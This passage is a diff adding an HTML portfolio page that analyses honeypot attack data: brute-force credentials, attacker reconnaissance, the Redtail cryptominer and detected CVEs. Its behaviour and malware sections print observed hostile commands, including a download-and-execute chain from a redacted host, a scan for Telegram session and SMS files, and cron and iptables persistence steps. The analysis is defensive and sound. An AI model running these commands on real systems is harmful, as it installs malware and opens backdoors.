@@ -1,0 +1,968 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'none'; style-src 'unsafe-inline'; img-src 'self'; object-src 'none'; base-uri 'none'; form-action 'none'">
+  <meta name="referrer" content="strict-origin-when-cross-origin">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <title>Honeypot Data Analysis | Cynglchf</title>
+
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { background: #1B1C1E; color: #F1F2F3; font-family: Arial, sans-serif; line-height: 1.7; }
+    header { padding: 22px 8%; display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #35373B; }
+    .logo { color: #F1F2F3; font-weight: bold; font-size: 19px; letter-spacing: 2px; text-decoration: none; }
+    nav { display: flex; gap: 24px; }
+    nav a, .back-link { color: #9A9DA3; text-decoration: none; font-size: 14px; }
+    nav a:hover, .back-link:hover { color: #FFFFFF; }
+    main { max-width: 1100px; margin: auto; padding: 75px 8%; }
+    .back-link { display: inline-block; margin-bottom: 35px; }
+    .project-number { color: #9A9DA3; font-size: 12px; letter-spacing: 2px; margin-bottom: 12px; }
+    h1 { font-size: clamp(32px, 6vw, 55px); line-height: 1.2; margin-bottom: 20px; }
+    .intro { color: #9A9DA3; font-size: 16px; max-width: 750px; margin-bottom: 30px; }
+    .project-meta { display: flex; flex-wrap: wrap; gap: 9px; margin-bottom: 55px; }
+    .project-meta span { background: #2D2F33; color: #D5D7DA; border: 1px solid #43464B; border-radius: 5px; padding: 5px 11px; font-size: 11px; letter-spacing: 0.5px; }
+    .content-section { background: #232427; border: 1px solid #35373B; border-radius: 10px; padding: 32px; margin-bottom: 20px; }
+    h2 { font-size: 22px; margin-bottom: 16px; }
+    .content-section p, .content-section ul { color: #9A9DA3; font-size: 15px; max-width: 780px; }
+    .content-section ul { padding-left: 22px; }
+    .content-section li { margin-bottom: 8px; }
+    .content-section a { color: #D5D7DA; }
+    img { display: block; width: 100%; max-width: 900px; margin: 24px auto; border-radius: 8px; border: 1px solid #35373B; }
+    footer { padding: 28px 8%; border-top: 1px solid #35373B; color: #8A8D93; font-size: 12px; text-align: center; }
+    @media (max-width: 600px) {
+      header { flex-direction: column; gap: 18px; }
+      main { padding: 50px 7%; }
+      .content-section { padding: 23px; }
+    }
+    html { scroll-behavior: smooth; }
+    .toc { flex-wrap: wrap; gap: 10px 22px; margin-bottom: 30px; }
+    .content-section h3 { font-size: 17px; margin: 28px 0 12px; }
+    .content-section > * + p, .content-section > * + ul, .content-section > pre, .content-section > .scroll, .content-section details { margin-top: 15px; }
+    .scroll { overflow-x: auto; }
+    table { border-collapse: collapse; width: 100%; font-size: 14px; color: #D5D7DA; }
+    th, td { text-align: left; vertical-align: top; padding: 8px 12px; border-bottom: 1px solid #35373B; }
+    pre { background: #1B1C1E; border: 1px solid #35373B; border-radius: 8px; padding: 14px; overflow-x: auto; }
+    code { font-size: 13px; }
+    td code, p code { overflow-wrap: anywhere; }
+    summary { cursor: pointer; color: #D5D7DA; }
+  </style>
+</head>
+<body>
+  <header>
+    <a class="logo" href="../index.html">Cynglchf</a>
+    <nav>
+      <a href="../index.html#projects">Projects</a>
+      <a href="https://github.com/Cynglchf">GitHub</a>
+    </nav>
+  </header>
+
+  <main>
+    <a class="back-link" href="../index.html#projects">← Back to projects</a>
+
+    <div class="project-number">PROJECT 02</div>
+
+    <h1>Honeypot Data Analysis</h1>
+
+    <p class="intro">This project analyses real attack data collected from a honeypot system.</p>
+
+    <div class="project-meta">
+      <span>CYBERSECURITY</span>
+      <span>HONEYPOT</span>
+      <span>T-POT</span>
+      <span>MICROSOFT AZURE</span>
+      <span>KIBANA</span>
+    </div>
+
+    <nav class="toc" aria-label="Contents"><a href="#introduction">Introduction</a><a href="#credential-analysis">Credential Analysis</a><a href="#attacker-behavior-analysis">Attacker Behavior Analysis</a><a href="#malware-analysis">Malware Analysis</a><a href="#cve-analysis">CVE Analysis</a><a href="#summary">Summary</a></nav>
+
+<section class="content-section">
+      <h2>Project Details</h2>
+      <ul>
+        <li><strong>Honeypot:</strong> <a href="https://github.com/telekom-security/tpotce" rel="noopener noreferrer">T-Pot</a></li>
+        <li><strong>Deployment:</strong> <a href="https://azure.microsoft.com/" rel="noopener noreferrer">Azure Virtual Machine</a></li>
+        <li><strong>Analysis and visualization:</strong> <a href="https://github.com/elastic/kibana" rel="noopener noreferrer">Kibana</a></li>
+      </ul>
+    </section>
+
+    <section class="content-section">
+      <h2>Project Showcase</h2>
+      <p>Attack map</p>
+      <img src="../assets/images/Attack_Map.png" alt="Attack map of the honeypot data">
+    </section>
+  <section class="content-section" id="introduction">
+<h2>Introduction</h2>
+
+<p>This section provides a short overview of the collected data establishing a baseline for further analysis. It presents the total number of attacks recorded and illustrates how these events are distributed across the deployed honeypots without delving into detailed analyses.</p>
+<p>This dataset consists of 11363 recorded attack events collected from a multi-honeypot deployment. Data was gathered continuously over a 10-hour period within a single day without interruptions. The environment included multiple honeypot services provided by <a href="https://github.com/telekom-security/tpotce">T-Pot</a> hosted on an <a href="https://azure.microsoft.com">Azure Virtual Machine</a> and the collected  data was analyzed and visualized using <a href="https://github.com/elastic/kibana">Kibana</a>.</p>
+<p>The table below presents the distribution of attacks across the deployed honeypots, highlighting each honeypots relative share of the overall attack activity.</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Honeypot</th>
+<th>Count</th>
+<th>% of total attacks (11363)</th>
+<th>Project link</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Honeytrap</td>
+<td>3976</td>
+<td>34,99%</td>
+<td><a href="https://github.com/armedpot/honeytrap/">GitHub</a></td>
+</tr>
+<tr>
+<td>Cowrie</td>
+<td>3579</td>
+<td>31,50%</td>
+<td><a href="https://github.com/cowrie/cowrie">GitHub</a></td>
+</tr>
+<tr>
+<td>Dionaea</td>
+<td>3323</td>
+<td>29,24%</td>
+<td><a href="https://github.com/DinoTools/dionaea">GitHub</a></td>
+</tr>
+<tr>
+<td>Tanner</td>
+<td>120</td>
+<td>1,06%</td>
+<td><a href="https://github.com/mushorg/tanner">GitHub</a></td>
+</tr>
+<tr>
+<td>Redishoneypot</td>
+<td>80</td>
+<td>0,70%</td>
+<td><a href="https://github.com/cypwnpwnsocute/RedisHoneyPot">GitHub</a></td>
+</tr>
+<tr>
+<td>H0neytr4p</td>
+<td>70</td>
+<td>0,62%</td>
+<td><a href="https://github.com/pbssubhash/h0neytr4p">GitHub</a></td>
+</tr>
+<tr>
+<td>Sentrypeer</td>
+<td>61</td>
+<td>0,54%</td>
+<td><a href="https://github.com/SentryPeer/SentryPeer">GitHub</a></td>
+</tr>
+<tr>
+<td>ConPot</td>
+<td>38</td>
+<td>0,33%</td>
+<td><a href="https://github.com/mushorg/conpot">GitHub</a></td>
+</tr>
+<tr>
+<td>Mailoney</td>
+<td>35</td>
+<td>0,31%</td>
+<td><a href="https://github.com/phin3has/mailoney">GitHub</a></td>
+</tr>
+<tr>
+<td>Adbhoney</td>
+<td>27</td>
+<td>0,24%</td>
+<td><a href="https://github.com/huuck/ADBHoney">GitHub</a></td>
+</tr>
+<tr>
+<td>ElasticPot</td>
+<td>18</td>
+<td>0,16%</td>
+<td><a href="https://gitlab.com/bontchev/elasticpot">GitLab</a></td>
+</tr>
+<tr>
+<td>Ciscoasa</td>
+<td>16</td>
+<td>0,14%</td>
+<td><a href="https://github.com/Cymmetria/ciscoasa_honeypot">GitHub</a></td>
+</tr>
+<tr>
+<td>Honeyaml</td>
+<td>11</td>
+<td>0,10%</td>
+<td><a href="https://github.com/mmta/honeyaml">GitHub</a></td>
+</tr>
+<tr>
+<td>Heralding</td>
+<td>6</td>
+<td>0,05%</td>
+<td><a href="https://github.com/johnnykv/heralding">GitHub</a></td>
+</tr>
+<tr>
+<td>Ipphoney</td>
+<td>3</td>
+<td>0,03%</td>
+<td><a href="https://gitlab.com/bontchev/ipphoney">GitLab</a></td>
+</tr>
+</tbody>
+</table></div>
+<p>From this point forward the data collected from the honeypots is presented and analysed.</p>
+</section>
+<section class="content-section" id="credential-analysis">
+<h2>Credential Analysis</h2>
+
+<p>The analysis of used credentials utilized data collected from a <a href="https://github.com/cowrie/cowrie">Cowrie</a> honeypot. <a href="https://github.com/cowrie/cowrie">Cowrie</a> is an interactive honeypot system that emulates SSH and Telnet services to lure attackers and record their activity. The dataset includes attempted usernames, passwords and the frequency of login attempts.</p>
+<h3>Attempted Usernames</h3>
+<p>The dataset shows that attempted usernames were generally common default or administrative accounts indicating the use of automated brute force tools. The table below summarizes the most frequently observed usernames and their occurrence counts in the analysed dataset:</p>
+<details><summary>Show full table (43 rows)</summary><div class="scroll"><table>
+<thead>
+<tr>
+<th>Username</th>
+<th>Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>admin</td>
+<td>49</td>
+</tr>
+<tr>
+<td>root</td>
+<td>43</td>
+</tr>
+<tr>
+<td>backup</td>
+<td>27</td>
+</tr>
+<tr>
+<td>centos</td>
+<td>27</td>
+</tr>
+<tr>
+<td>ec2-user</td>
+<td>27</td>
+</tr>
+<tr>
+<td>mysql</td>
+<td>27</td>
+</tr>
+<tr>
+<td>nginx</td>
+<td>27</td>
+</tr>
+<tr>
+<td>postgres</td>
+<td>24</td>
+</tr>
+<tr>
+<td>pi</td>
+<td>19</td>
+</tr>
+<tr>
+<td>es</td>
+<td>18</td>
+</tr>
+<tr>
+<td>ftp</td>
+<td>18</td>
+</tr>
+<tr>
+<td>guest</td>
+<td>18</td>
+</tr>
+<tr>
+<td>newuser</td>
+<td>18</td>
+</tr>
+<tr>
+<td>oracle</td>
+<td>18</td>
+</tr>
+<tr>
+<td>tempuser</td>
+<td>18</td>
+</tr>
+<tr>
+<td>test</td>
+<td>18</td>
+</tr>
+<tr>
+<td>ubuntu</td>
+<td>18</td>
+</tr>
+<tr>
+<td>user</td>
+<td>18</td>
+</tr>
+<tr>
+<td>admin1</td>
+<td>9</td>
+</tr>
+<tr>
+<td>apache</td>
+<td>9</td>
+</tr>
+<tr>
+<td>debian</td>
+<td>9</td>
+</tr>
+<tr>
+<td>deploy</td>
+<td>9</td>
+</tr>
+<tr>
+<td>developer</td>
+<td>9</td>
+</tr>
+<tr>
+<td>docker</td>
+<td>9</td>
+</tr>
+<tr>
+<td>dspace</td>
+<td>9</td>
+</tr>
+<tr>
+<td>fedora</td>
+<td>9</td>
+</tr>
+<tr>
+<td>ftpuser</td>
+<td>9</td>
+</tr>
+<tr>
+<td>git</td>
+<td>9</td>
+</tr>
+<tr>
+<td>mongodb</td>
+<td>9</td>
+</tr>
+<tr>
+<td>nagios</td>
+<td>9</td>
+</tr>
+<tr>
+<td>operator</td>
+<td>9</td>
+</tr>
+<tr>
+<td>redhat</td>
+<td>9</td>
+</tr>
+<tr>
+<td>redis</td>
+<td>9</td>
+</tr>
+<tr>
+<td>svn</td>
+<td>9</td>
+</tr>
+<tr>
+<td>tomcat</td>
+<td>9</td>
+</tr>
+<tr>
+<td>weblogic</td>
+<td>9</td>
+</tr>
+<tr>
+<td>webmaster</td>
+<td>9</td>
+</tr>
+<tr>
+<td>www</td>
+<td>9</td>
+</tr>
+<tr>
+<td>www-data</td>
+<td>9</td>
+</tr>
+<tr>
+<td>administrator</td>
+<td>8</td>
+</tr>
+<tr>
+<td>sa</td>
+<td>8</td>
+</tr>
+<tr>
+<td>stefanie</td>
+<td>4</td>
+</tr>
+<tr>
+<td>(empty)</td>
+<td>2</td>
+</tr>
+</tbody>
+</table></div></details>
+<p>Results were compared against a small but widely used and publicly available list from the <a href="https://github.com/danielmiessler/SecLists">SecLists</a>-project "top-usernames-shortlist.txt" which contains commonly used usernames often employed in penetration testing. The comparison indicates that most usernames observed in our dataset are included in this list, supporting the observation that attacks primarily targeted common default and administrative accounts. No percentage comparison was made, as the reference list is significantly smaller than our dataset and does not provide a reliable relative metric. The comparison was intended solely to confirm that the usernames used are widely known rather than to provide a relative metric.</p>
+<h3>Attempted Passwords</h3>
+<p>Attempted passwords were mostly simple and easily guessable. The table below lists the most common exposed passwords. Less common or more complex passwords have been anonymized with *** for safety and privacy, but more common passwords (including many from wordlists such as rockyou.txt) are shown because they are publicly known and trivially simple. These observations suggest that the attacks largely relied on automated brute force techniques leveraging known usernames and common passwords. The table below summarizes the most frequently observed passwords and their occurrence counts in the analysed dataset:</p>
+<details><summary>Show full table (48 rows)</summary><div class="scroll"><table>
+<thead>
+<tr>
+<th>Password</th>
+<th>Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>password</td>
+<td>47</td>
+</tr>
+<tr>
+<td>111111</td>
+<td>45</td>
+</tr>
+<tr>
+<td>123123</td>
+<td>45</td>
+</tr>
+<tr>
+<td>12345</td>
+<td>45</td>
+</tr>
+<tr>
+<td>12345678</td>
+<td>45</td>
+</tr>
+<tr>
+<td>123456789</td>
+<td>45</td>
+</tr>
+<tr>
+<td>qwerty</td>
+<td>45</td>
+</tr>
+<tr>
+<td>123456</td>
+<td>44</td>
+</tr>
+<tr>
+<td>1234567</td>
+<td>27</td>
+</tr>
+<tr>
+<td>000000</td>
+<td>18</td>
+</tr>
+<tr>
+<td>123</td>
+<td>18</td>
+</tr>
+<tr>
+<td>1234</td>
+<td>18</td>
+</tr>
+<tr>
+<td>1q2w3e4r</td>
+<td>18</td>
+</tr>
+<tr>
+<td>654321</td>
+<td>18</td>
+</tr>
+<tr>
+<td>P@ssw0rd</td>
+<td>18</td>
+</tr>
+<tr>
+<td>passw0rd</td>
+<td>18</td>
+</tr>
+<tr>
+<td>password1</td>
+<td>18</td>
+</tr>
+<tr>
+<td>(empty)</td>
+<td>14</td>
+</tr>
+<tr>
+<td>admin</td>
+<td>8</td>
+</tr>
+<tr>
+<td>postgres</td>
+<td>7</td>
+</tr>
+<tr>
+<td>***</td>
+<td>4</td>
+</tr>
+<tr>
+<td>root</td>
+<td>4</td>
+</tr>
+<tr>
+<td>centos</td>
+<td>2</td>
+</tr>
+<tr>
+<td>ubuntu</td>
+<td>2</td>
+</tr>
+<tr>
+<td>warrior1</td>
+<td>2</td>
+</tr>
+<tr>
+<td>5404</td>
+<td>1</td>
+</tr>
+<tr>
+<td>554455</td>
+<td>1</td>
+</tr>
+<tr>
+<td>555888</td>
+<td>1</td>
+</tr>
+<tr>
+<td>56835683</td>
+<td>1</td>
+</tr>
+<tr>
+<td>68camaro</td>
+<td>1</td>
+</tr>
+<tr>
+<td>741236</td>
+<td>1</td>
+</tr>
+<tr>
+<td>789123456</td>
+<td>1</td>
+</tr>
+<tr>
+<td>852654</td>
+<td>1</td>
+</tr>
+<tr>
+<td>88888888</td>
+<td>1</td>
+</tr>
+<tr>
+<td>***</td>
+<td>1</td>
+</tr>
+<tr>
+<td>951159</td>
+<td>1</td>
+</tr>
+<tr>
+<td>96385274</td>
+<td>1</td>
+</tr>
+<tr>
+<td>9669</td>
+<td>1</td>
+</tr>
+<tr>
+<td>Admin123</td>
+<td>1</td>
+</tr>
+<tr>
+<td>Admin@123</td>
+<td>1</td>
+</tr>
+<tr>
+<td>Wq</td>
+<td>1</td>
+</tr>
+<tr>
+<td>a123321</td>
+<td>1</td>
+</tr>
+<tr>
+<td>abcd1234</td>
+<td>1</td>
+</tr>
+<tr>
+<td>aces</td>
+<td>1</td>
+</tr>
+<tr>
+<td>acoustic</td>
+<td>1</td>
+</tr>
+<tr>
+<td>acura1</td>
+<td>1</td>
+</tr>
+<tr>
+<td>admin123</td>
+<td>1</td>
+</tr>
+<tr>
+<td>adonai</td>
+<td>1</td>
+</tr>
+</tbody>
+</table></div></details>
+<p>Attempted passwords observed in the attacks were similarly compared against the publicly available rockyou.txt wordlist using exact string matching. Rockyou.txt is an extensive collection of leaked passwords and therefore the comparison was not intended to produce a relative metric. Instead it served only to determine whether the passwords seen in the dataset also appear in this well-known corpus of leaked credentials. Of the 47 unique passwords observed in the dataset 43 were found in rockyou.txt. The four passwords not present in the list are shown in the table below with two entries have been anonymized (***) for safety.</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Password</th>
+<th>Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>***</td>
+<td>4</td>
+</tr>
+<tr>
+<td>centos</td>
+<td>2</td>
+</tr>
+<tr>
+<td>***</td>
+<td>1</td>
+</tr>
+<tr>
+<td>Wq</td>
+<td>1</td>
+</tr>
+</tbody>
+</table></div>
+<h3>Username and Password Combinations</h3>
+<p>According to the honeypot data attackers mostly tried combinations of simple, publicly known passwords and usernames. Only a small fraction of attempts involved less common or more complex passwords which highlights the importance of basic security measures such as avoiding default usernames and using strong complex passwords.</p>
+<p>In this project the honeypot received a high volume of attacks simply because it was exposed to the public internet with open ports. This shows that using strong passwords and non-guessable usernames is especially important for small or lesser-known businesses as it greatly reduces the risk of successful attacks.</p>
+<p>Note: Attackers often target real organizations by leveraging employees actual names or predictable username patterns. This makes it especially important to ensure that usernames are not easily guessable and maintain sufficient complexity, in addition to enforcing strong password policies.</p>
+<p>The table below shows the passwords most frequently used in combination with the top three most common usernames:</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Username</th>
+<th>Password</th>
+<th>Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>admin</td>
+<td>admin</td>
+<td>2</td>
+</tr>
+<tr>
+<td>admin</td>
+<td>***</td>
+<td>2</td>
+</tr>
+<tr>
+<td>admin</td>
+<td>password</td>
+<td>2</td>
+</tr>
+<tr>
+<td>root</td>
+<td>admin</td>
+<td>6</td>
+</tr>
+<tr>
+<td>root</td>
+<td>root</td>
+<td>4</td>
+</tr>
+<tr>
+<td>root</td>
+<td>***</td>
+<td>2</td>
+</tr>
+<tr>
+<td>backup</td>
+<td>password</td>
+<td>2</td>
+</tr>
+<tr>
+<td>backup</td>
+<td>qwerty</td>
+<td>2</td>
+</tr>
+<tr>
+<td>backup</td>
+<td>12345</td>
+<td>2</td>
+</tr>
+</tbody>
+</table></div>
+<p>Unusual password was used with both admin and root usernames from two distinct source IPs. The password does not appear in SecLists or other public lists, so it is not disclosed here. The IPs from China and the United States made the attempts exactly one hour apart suggesting an automated scan of public IPs.</p>
+<p>This indicates that the attacker likely attempted to use a leaked or guessed password against public IP addresses using automated tools.</p>
+<h3>Conclusion</h3>
+<p>The analysis shows that attackers mostly attempted simple publicly known usernames and passwords. Only a small fraction of attempts involved less common or more complex credentials. Usernames were generally easy to guess emphasizing the need for non-guessable usernames alongside strong and complex passwords. The data also indicates that exposing public IPs with open ports significantly increases the likelihood of being targeted by attackers.</p>
+<p>Since attackers targeting real-world organizations often leverage employees actual names and predictable username patterns this data underscores the importance of enforcing both complex usernames and strong password policies.</p>
+</section>
+<section class="content-section" id="attacker-behavior-analysis">
+<h2>Attacker Behavior Analysis</h2>
+
+<p>This section analyses the attacker's behavior, focusing on reconnaissance activities targeting the system as well as the downloading and execution of malicious files. The analysis demonstrates how the attacker first mapped the target environment, removed competing cryptominers and prepared the system for deploying their own malicious files.</p>
+<h3>Reconnaissance Activity</h3>
+<h3>Top 10 Most Used Commands</h3>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Command Line Input</th>
+<th>Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>/ip cloud print</td>
+<td>4</td>
+</tr>
+<tr>
+<td>cat /proc/uptime 2 &gt; /dev/null | cut -d. -f1</td>
+<td>4</td>
+</tr>
+<tr>
+<td>uname -a</td>
+<td>3</td>
+</tr>
+<tr>
+<td>Accept-Encoding: gzip</td>
+<td>2</td>
+</tr>
+<tr>
+<td>cat /proc/cpuinfo</td>
+<td>2</td>
+</tr>
+<tr>
+<td>echo Hi | cat -n</td>
+<td>2</td>
+</tr>
+<tr>
+<td>ifconfig</td>
+<td>2</td>
+</tr>
+<tr>
+<td>locate D877F783D5D3EF8Cs</td>
+<td>2</td>
+</tr>
+<tr>
+<td><code>ls -la ~/.local/share/TelegramDesktop/tdata /home/*/.local/share/TelegramDesktop/tdata /dev/ttyGSM* /dev/ttyUSB-mod* /var/spool/sms/* /var/log/smsd.log /etc/smsd.conf* /usr/bin/qmuxd /var/qmux_connect_socket /etc/config/simman /dev/modem* /var/config/sms/*</code></td>
+<td>2</td>
+</tr>
+<tr>
+<td>ps -ef | grep '[Mm]iner'</td>
+<td>2</td>
+</tr>
+</tbody>
+</table></div>
+<p>Based on the observed commands the attacker was conducting reconnaissance with the goal of gathering as much information as possible about the target system. They collected details about the operating system, hardware and network configuration using commands such as uname -a, cat /proc/cpuinfo, ifconfig and cat /proc/uptime. This information was likely used to assess the system's performance capabilities and determine whether it could be used for cryptomining as well as to check whether any mining software was already running on the machine.</p>
+<h3>Breaking Down a Malicious Command</h3>
+<p>One of these commands was specifically used to download and execute a malicious file which I will now examine as an example. Analysis of this command reveals the attacker's sequence of actions as follows:</p>
+<p>The attacker began by changing the directory to /data/local/tmp/ which is typically used for storing temporary files. After that they cleared the directory by removing all of its contents.</p>
+<pre><code class="language-Plaintext">cd /data/local/tmp/; rm*
+</code></pre>
+<p>Next the attacker used the wget command to download a malicious file and relied on the curl command as a backup in case wget was not installed.</p>
+<pre><code class="language-Plaintext">busybox wget http://&lt;IP-ADDRESS&gt;/arm7.urbotnetisass
+curl http://&lt;IP-ADDRESS&gt;/arm7.urbotnetisass -O
+</code></pre>
+<p>Finally the attacker granted execution permissions to the downloaded file and executed it.</p>
+<pre><code class="language-Plaintext">
+chmod +x arm7.urbotnetisass
+./arm7.urbotnetisass android
+</code></pre>
+<p>The same actions were also performed on all of the following files:</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Malicious Files</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>arm.urbotnetisass</td>
+</tr>
+<tr>
+<td>arm5.urbotnetisass</td>
+</tr>
+<tr>
+<td>arm6.urbotnetisass</td>
+</tr>
+<tr>
+<td>arm7.urbotnetisass</td>
+</tr>
+<tr>
+<td>x86_32.urbotnetisass</td>
+</tr>
+<tr>
+<td>mips.urbotnetisass</td>
+</tr>
+<tr>
+<td>mipsel.urbotnetisass</td>
+</tr>
+</tbody>
+</table></div>
+<p>Based on the previously observed commands it can be concluded that the attacks related to downloading and executing the malicious binaries were fully automated. The files are downloaded using the wget command and if wget is not available curl is used as fallback. In addition the attacker downloads several different files at once, all of which are subjected to the same previously identified commands in the hope that at least one of the malicious files will be executed.</p>
+<h3>Conclusion</h3>
+<p>It appears that the attacker likely leveraged a botnet to carry out multiple attacks. The attack chain started with reconnaissance to map the target system's hardware, operating system and network configuration as well as to identify any competing mining software. This was followed by an automated process to download and execute multiple malicious binaries for different architectures to increase the chance that at least one binary would run.</p>
+<p>The data does not show whether the reconnaissance and the file deployment were carried out by the same attacker. Reconnaissance commands were observed more often than malicious file downloads, and the honeypot may have been probed by several attackers. The most common commands were each seen only a few times (2–4), so conclusions drawn from them are tentative.</p>
+<p>Some of the observed activity, such as checking for running miners, suggests an interest in cryptomining and competing miners. The extensive automation, use of fallback download methods and deployment of multiple binaries indicate an approach designed to ensure successful execution on as many systems as possible.</p>
+</section>
+<section class="content-section" id="malware-analysis">
+<h2>Malware Analysis</h2>
+
+<p>The files analyzed in this report were originally collected from a honeypot environment where they had been uploaded during malicious activity. The collected files are:</p>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>Filename</th>
+<th>Virustotal</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>clean.sh</td>
+<td><a href="https://www.virustotal.com/gui/file/d46555af1173d22f07c37ef9c1e0e74fd68db022f2b6fb3ab5388d2c5bc6a98e/">Virustotal</a></td>
+</tr>
+<tr>
+<td>redtail.arm7</td>
+<td><a href="https://www.virustotal.com/gui/file/be8f32a15a3077ab8f5d25236d6e7b491cd216028f77d27bed5df333ff7c56c0">Virustotal</a></td>
+</tr>
+<tr>
+<td>redtail.arm8</td>
+<td><a href="https://www.virustotal.com/gui/file/54b2d5f2a6f711e3b9d6d23466b4d841137b61518d49d432d265af931a797b0a">Virustotal</a></td>
+</tr>
+<tr>
+<td>redtail.i686</td>
+<td><a href="https://www.virustotal.com/gui/file/9a29013698f27f568f1e6e07c2f121b133bb4418b5cd52c3d4dc3a668a1b359e">Virustotal</a></td>
+</tr>
+<tr>
+<td>redtail.x86_64</td>
+<td><a href="https://www.virustotal.com/gui/file/f5ed87690ff6ab07868a23054d73b173f620b9d0abbfe4e16a0e0111ae0d73af">Virustotal</a></td>
+</tr>
+</tbody>
+</table></div>
+<p>Before moving on to the detailed analysis of the <strong>Redtail</strong> malware I will briefly introduce the <strong>clean.sh</strong> shell script that was found alongside the collected samples. After this brief introduction I will begin the in‑depth malware analysis of the <strong>redtail.arm7</strong> malware sample.</p>
+<h3>Shell Script clean.sh</h3>
+<p><a href="https://www.virustotal.com/">Virustotal</a> provides us the following information about the <strong>clean.sh</strong> file:</p>
+<pre><code class="language-plaintext">The script performs the following actions:
+
+1. Disables and stops a service named 'c3pool_miner'.
+
+2. Removes any crontab entries containing specific commands or patterns related to downloading files, executing commands,
+or establishing network connections. This is done by iterating through user and system crontabs, as well as cron directories,
+and filtering out any matching entries.
+
+3. Cleans up temporary directories by removing all files within '/tmp', '/var/tmp', and '/dev/shm'.
+</code></pre>
+<p>Analysis of the malicious file revealed that <strong>clean.sh</strong> is a shell script designed to remove competing malware particularly other cryptominers before deploying the attacker's own payload. For this reason I briefly examined this script before moving on to the analysis of <strong>Redtail</strong> as it is executed prior to deploying Redtail onto the target system and helps us understand the overall malware chain.</p>
+<h3>Malware Analysis of Redtail</h3>
+<p>Next I will analyse the <strong>redtail.arm7</strong> malware sample, with all information about the malware's behavior obtained and analyzed entirely from <a href="https://www.joesandbox.com/analysis/1812440/0/html">Malware Analysis Report</a> by <a href="https://www.joesandbox.com">JoeSandBox</a></p>
+<p><strong>Redtail</strong> is a malicious <a href="https://github.com/xmrig/xmrig">XMRig</a>‑based cryptojacking-malware that exploits the victim's system resources to mine cryptocurrency for the attacker. It begins its operation by collecting basic information about the infected system. It reads files such as /proc/cpuinfo and /proc/meminfo, which indicates that the malware wants to identify the device's hardware capabilities. This matches with the behavior seen earlier in the Top 10 Most Used Commands list in <a href="#attacker-behavior-analysis">Attacker Behavior Analysis</a>, which also included the commands such as cat /proc/cpuinfo.</p>
+<p>The malware also tries to hide itself by packing its executable with UPX to obfuscate its data and make analysis more difficult.</p>
+<h3>Persistence</h3>
+<p>The malware implements multiple persistence mechanisms that ensure it starts automatically whenever the system is rebooted. Its persistence relies primarily on cron scheduling and manipulation of firewall rules to maintain access to the compromised device.</p>
+<h3>Cron-based Persistence</h3>
+<p>The malware establishes cron-based persistence through two main steps:</p>
+<p>First the malware deletes all existing cron tasks on the system using the command:</p>
+<pre><code class="language-Plaintext">sh -c &quot;crontab -r &gt;/dev/null 2&gt;&amp;1
+</code></pre>
+<p>After clearing all existing cron tasks the malware adds its own cron entry that runs at every system startup:</p>
+<pre><code class="language-Plaintext">echo &quot;@reboot /tmp/arm7.elf&quot; | crontab -
+</code></pre>
+<h3>Firewall-Based Persistence</h3>
+<p>As an additional persistence method the malware modifies iptables firewall rules.</p>
+<p>First the malware removes all firewall rules with the command:</p>
+<pre><code class="language-Plaintext">sh -c &quot;iptables -F &gt;/dev/null 2&gt;&amp;1;
+</code></pre>
+<p>Next the malware opens port 34015 which the attacker can use to access the system:</p>
+<pre><code class="language-Plaintext">iptables -I INPUT -p tcp --dport 34015 -j ACCEPT
+</code></pre>
+<p>As a final step the malware adds a rule to permit SSH connections from the attacker-controlled IP address:</p>
+<pre><code class="language-Plaintext">iptables -C INPUT -p tcp --dport 22 -s &lt;IP-ADRESS&gt; -j ACCEPT 2&gt;/dev/null || iptables -A INPUT -p tcp --dport 22 -s &lt;IP-ADRESS&gt; -j ACCEPT
+</code></pre>
+<h3>Conclusions</h3>
+<p>Analysis of the malicious files collected from the honeypot revealed that the attack consists of a two‑stage process. The attack chain begins with the execution of the clean.sh shell script which removes competing cryptojacking malware and prepares the system for the attacker's payload. After this the <strong>Redtail</strong> cryptojacking malware is executed, exploiting the infected device's computing resources for cryptocurrency mining, establishing persistence through cron jobs, firewall rule manipulation and obfuscating its code to evade detection.</p>
+</section>
+<section class="content-section" id="cve-analysis">
+<h2>CVE Analysis</h2>
+
+<p>This section presents an analysis of the CVE (Common Vulnerabilities and Exposures) entries detected in the honeypot environment showing the most frequently observed CVEs based on the collected data.</p>
+<h3>Suricata CVE - Top 10</h3>
+<div class="scroll"><table>
+<thead>
+<tr>
+<th>CVE(s)</th>
+<th>Count</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2002-0013">CVE-2002-0013</a> / <a href="https://www.cve.org/CVERecord?id=CVE-2002-0012">CVE-2002-0012</a></td>
+<td>19</td>
+<td><strong>CVE-2002-0013:</strong> SNMPv1 request-handling vulnerability allowing remote denial of service or privilege escalation. <br> <strong>CVE-2002-0012:</strong> SNMPv1 trap-handling vulnerability allowing remote denial of service or privilege escalation</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2002-0013">CVE-2002-0013</a> / <a href="https://www.cve.org/CVERecord?id=CVE-2002-0012">CVE-2002-0012</a> / <a href="https://www.cve.org/CVERecord?id=CVE-1999-0517">CVE-1999-0517</a></td>
+<td>14</td>
+<td><strong>CVE-1999-0517:</strong> SNMP vulnerability due to default, null or missing community names.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2001-0414">CVE-2001-0414</a></td>
+<td>9</td>
+<td>Buffer overflow in ntpd allowing remote denial of service or possible arbitrary code execution via a long readvar argument.</td>
+</tr>
